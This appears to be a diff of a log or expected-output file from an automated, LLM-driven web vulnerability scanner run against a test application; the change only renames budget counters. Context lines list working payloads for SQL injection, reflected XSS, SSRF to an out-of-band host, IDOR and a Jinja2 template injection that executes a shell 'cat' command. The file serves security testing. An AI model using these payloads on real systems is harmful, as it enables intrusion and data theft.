@@ -9,7 +9,7 @@
    1:35  attack    submitted      injection   Possible SQL injection in GET /search id parameter  GET /search?id=0%20UNION%20SELECT%20value%20FROM%20secrets--
    1:48  attack    submitted      xss         Reflected XSS in GET /reflect q parameter  GET /reflect?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E
    1:56  attack    submitted      xss         Stored XSS: /submit message rendered unescaped on /inbox  POST /submit
-   2:00  attack    budget         $0.0244 of $2.00  calls 14  tokens 109812 in, 4121 out
+   2:00  attack    budget         $0.0244 of $2.00  LLM calls 14  tokens 109812 in, 4121 out
    2:07  attack    submitted      ssrf        Server-side request forgery in GET /fetch url parameter  GET /fetch?url=http%3A%2F%2Fzt-oob%3A8080%2Ft-8c41d2
    2:18  attack    submitted      authz       IDOR: GET /api/notes/<id> returns any user's note without an ownership check  GET /api/notes/1
    2:29  attack    submitted      ssti        Jinja2 SSTI in GET /render name parameter reads files  GET /render?name=%7B%7Bcycler.__init__.__globals__.os.popen(%27cat%20%2Ftmp%2Fzt_ssti_flag.txt%27).read()%7D%7D
@@ -28,4 +28,4 @@
    3:31  teardown  complete       7.3s
    3:31  report    started
    3:31  report    complete       0.2s
-                   budget         final  $0.0359 of $2.00  calls 22  tokens 161639 in, 5973 out
+                   budget         final  $0.0359 of $2.00  LLM calls 22  tokens 161639 in, 5973 out
